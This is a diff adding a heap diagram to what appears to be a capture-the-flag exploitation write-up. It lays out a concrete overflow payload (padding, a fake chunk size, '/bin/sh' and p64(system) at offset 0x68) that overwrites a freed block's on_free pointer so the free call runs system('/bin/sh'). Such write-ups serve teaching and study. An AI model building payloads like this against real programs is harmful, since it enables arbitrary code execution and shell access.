@@ -61,6 +61,23 @@ result: [ data1(B0) ][ meta1 ]  <- adjacent!
 
 Chunk math: `meta1 = B0 + 0x50`, `meta1->on_free = B0 + 0x68` → **input offset `0x68` overwrites `on_free`.**
 
+### Heap diagram — overflow from `data1` into the adjacent `meta1`
+
+tcache reuse puts the 0x40 `data1` buffer right before `meta1`, so the 0x80-byte
+`read(0, data1, …)` runs straight through `data1` into `meta1`'s fields:
+
+```
+   offset  bytes                       lands on
+   ──────  ──────────────────────────  ─────────────────────────────────────
+   0x00    b"A"*0x48                    data1 body  (ignored)
+   0x48    p64(0x31)                    meta1 chunk size   (keeps free() safe)
+   0x50    b"/bin/sh\0"                 meta1[0]  →  system's arg (rdi = &meta1)
+   0x58    b"B"*0x10                    meta1.label
+   0x68    p64(system)                  meta1->on_free     ◄── hijack
+
+   free_block(1)  ⇒  meta1->on_free(meta1)  =  system("/bin/sh")
+```
+
 > **Keep block0's input short (`init`, 4B).** block0's read can also overflow, but there `data0` is followed only by the top chunk; writing long **corrupts top** and breaks block1's `meta1` allocation (carved from top).
 
 ---
